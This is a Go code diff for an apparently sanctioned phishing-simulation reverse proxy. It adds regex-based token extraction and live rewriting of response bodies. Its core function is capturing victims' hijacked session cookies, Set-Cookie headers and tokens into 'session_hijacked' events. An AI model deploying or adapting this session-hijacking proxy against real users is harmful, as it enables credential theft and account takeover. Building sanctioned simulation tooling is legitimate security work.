@@ -30,7 +30,8 @@ const (
 // ingest boundary (source="proxy"). kind is "creds" or "session"; token
 // attributes the event to a campaign recipient. payload carries field/cookie
 // name->value pairs (and, for session captures, the raw Set-Cookie headers of
-// the hijacked cookies). The proxy is policy-blind: it always ships values,
+// the hijacked cookies plus any schema-v2 token_capture values under
+// "tokens"). The proxy is policy-blind: it always ships values,
 // and the ORCHESTRATOR decides their fate — sanitizeEnginePayload strips them
 // from the names-only event, and when the tenant policy is full_capture the
 // ingest additionally stores the full payload AES-256-GCM-encrypted in the
@@ -299,23 +300,44 @@ func (in *Instance) provenance() map[string]any {
 	return map[string]any{"clone_snapshot_hash": in.clone.hash}
 }
 
-// modifyResponse evaluates the session success indicators against the upstream
-// response and, on a match, records a session_hijacked event carrying the
-// hijacked cookie name->value pairs plus the raw Set-Cookie headers of those
-// cookies, and the non-secret upstream host. The proxy stays policy-blind:
-// values are stripped at ingest for capture_only tenants, and vaulted
-// encrypted there for full_capture tenants (M12, ADR-0003).
+// modifyResponse is the response-side pipeline (schema v2): it reads the body
+// once when any stage needs it, evaluates the session success indicators
+// against the ORIGINAL body, emits the session_hijacked event (token_capture
+// values merged), and only then applies live sub_filters rewriting. Detection
+// and token extraction deliberately see the original body: rewriting happens
+// after them so captured values are never mangled by the proxy's own
+// replacements. The proxy stays policy-blind: values are stripped at ingest
+// for capture_only tenants, and vaulted encrypted there for full_capture
+// tenants (M12, ADR-0003). Live rewriting runs regardless of capture — it
+// shapes what the victim sees, not what is recorded.
 func (in *Instance) modifyResponse(resp *http.Response) error {
-	if in.sink == nil {
-		return nil
+	sfs := in.subFiltersFor(resp.Header.Get("Content-Type"))
+	var body []byte
+	rewritable := false // body was fully buffered, so it may be swapped
+	if in.compiled.NeedsBody {
+		body = in.readBoundedBody(resp)
+		// len == cap means only a (possibly truncated) prefix was read; a
+		// prefix is never rewritten — that would corrupt the remainder.
+		rewritable = int64(len(body)) < in.compiled.Capture.MaxBodyBytes &&
+			int64(len(body)) <= MaxSubfilterBodyBytes
+	} else if len(sfs) > 0 {
+		body = in.readBodyForRewrite(resp)
+		rewritable = int64(len(body)) <= MaxSubfilterBodyBytes
 	}
 	token, _ := resp.Request.Context().Value(tokenKey{}).(string)
-	if token == "" {
-		return nil
+	if in.sink != nil && token != "" && in.successMatches(resp, body) {
+		in.emitSession(resp, token, body)
 	}
-	if !in.successMatches(resp) {
-		return nil
+	if rewritable && len(sfs) > 0 {
+		in.applySubFilters(resp, body, sfs)
 	}
+	return nil
+}
+
+// emitSession records a session_hijacked event carrying the hijacked cookie
+// name->value pairs plus the raw Set-Cookie headers of those cookies, the
+// non-secret upstream host, and any token_capture extractions under "tokens".
+func (in *Instance) emitSession(resp *http.Response, token string, body []byte) {
 	cookieNames := in.hijackedCookieNames(resp)
 	cookieVals := responseCookieValues(resp)
 	cookies := make(map[string]string, len(cookieNames))
@@ -329,17 +351,17 @@ func (in *Instance) modifyResponse(resp *http.Response) error {
 	if raws := rawSetCookies(resp, cookieNames); len(raws) > 0 {
 		payload["set_cookie"] = raws
 	}
+	if tokens := extractTokens(resp, body, in.compiled.TokenCapture); len(tokens) > 0 {
+		payload["tokens"] = tokens
+	}
 	in.sink.Capture(resp.Request.Context(), KindSession, token, payload, in.provenance(), time.Now().UTC())
-	return nil
 }
 
-// successMatches evaluates the compiled indicators in order. The response body
-// is read (bounded, then restored) only when a body_regex indicator exists.
-func (in *Instance) successMatches(resp *http.Response) bool {
-	var body []byte
-	if in.compiled.NeedsBody {
-		body = in.readBoundedBody(resp)
-	}
+// successMatches evaluates the compiled indicators in order against the
+// response and the body modifyResponse already read (empty when none was
+// needed — body reading is owned there so indicators and token extraction
+// both see the original body).
+func (in *Instance) successMatches(resp *http.Response, body []byte) bool {
 	setCookies := responseCookieNames(resp)
 	for _, ind := range in.compiled.SuccessIndicators {
 		switch ind.Type {
@@ -376,6 +398,105 @@ func (in *Instance) readBoundedBody(resp *http.Response) []byte {
 		io.Closer
 	}{io.MultiReader(bytes.NewReader(buf), resp.Body), resp.Body}
 	return buf
+}
+
+// readBodyForRewrite reads the response body for live rewriting when no
+// body_regex indicator already forced a read. Compressed bodies (any
+// Content-Encoding other than identity) are skipped — rewriting must not
+// corrupt encoded streams, and matching tokens against compressed bytes would
+// be meaningless. The read is capped at MaxSubfilterBodyBytes+1 so oversize
+// bodies are detected; whatever was read is always restored to the stream
+// (prefix + remainder), so the victim still receives the complete body.
+func (in *Instance) readBodyForRewrite(resp *http.Response) []byte {
+	if resp.Body == nil {
+		return nil
+	}
+	if enc := strings.TrimSpace(resp.Header.Get("Content-Encoding")); enc != "" && !strings.EqualFold(enc, "identity") {
+		return nil
+	}
+	buf, _ := io.ReadAll(io.LimitReader(resp.Body, MaxSubfilterBodyBytes+1))
+	resp.Body = struct {
+		io.Reader
+		io.Closer
+	}{io.MultiReader(bytes.NewReader(buf), resp.Body), resp.Body}
+	return buf
+}
+
+// subFiltersFor returns the compiled sub_filters whose content-type set
+// contains this response's media type (parameter-stripped, lowercased). An
+// unparseable, absent, or unmatched Content-Type disables rewriting.
+func (in *Instance) subFiltersFor(contentType string) []SubFilter {
+	if len(in.compiled.SubFilters) == 0 {
+		return nil
+	}
+	mt, _, err := mime.ParseMediaType(contentType)
+	if err != nil {
+		mt = contentType
+	}
+	mt = strings.ToLower(strings.TrimSpace(mt))
+	if mt == "" {
+		return nil
+	}
+	var out []SubFilter
+	for _, sf := range in.compiled.SubFilters {
+		if containsStr(sf.ContentTypes, mt) {
+			out = append(out, sf)
+		}
+	}
+	return out
+}
+
+// extractTokens evaluates the compiled token_capture rules against the success
+// response. in=header matches the named response header's first value; in=body
+// matches the bounded body modifyResponse read (compressed bodies are never
+// decoded, so they yield nothing). Group 0 yields the whole match, n>0 the nth
+// submatch; a non-matching rule contributes nothing.
+func extractTokens(resp *http.Response, body []byte, rules []TokenCaptureRule) map[string]string {
+	if len(rules) == 0 {
+		return nil
+	}
+	out := make(map[string]string, len(rules))
+	for _, rule := range rules {
+		switch rule.In {
+		case TokenInHeader:
+			hv := resp.Header.Get(rule.Header)
+			if hv == "" {
+				continue
+			}
+			if m := rule.Re.FindStringSubmatch(hv); m != nil && rule.Group < len(m) {
+				out[rule.Name] = m[rule.Group]
+			}
+		case TokenInBody:
+			if len(body) == 0 {
+				continue
+			}
+			if m := rule.Re.FindSubmatch(body); m != nil && rule.Group < len(m) {
+				out[rule.Name] = string(m[rule.Group])
+			}
+		}
+	}
+	return out
+}
+
+// applySubFilters runs the matching sub_filters sequentially over the fully
+// buffered body and, when anything changed, swaps the response body and fixes
+// Content-Length (both the framed length and the header when present).
+func (in *Instance) applySubFilters(resp *http.Response, body []byte, sfs []SubFilter) {
+	if len(body) == 0 || len(sfs) == 0 {
+		return
+	}
+	out := body
+	for _, sf := range sfs {
+		out = sf.Match.ReplaceAll(out, sf.Replace)
+	}
+	if bytes.Equal(out, body) {
+		return
+	}
+	resp.ContentLength = int64(len(out))
+	if resp.Header.Get("Content-Length") != "" {
+		resp.Header.Set("Content-Length", strconv.Itoa(len(out)))
+	}
+	resp.Body = io.NopCloser(bytes.NewReader(out))
 }
 
 // hijackedCookieNames returns the configured session cookie names that the
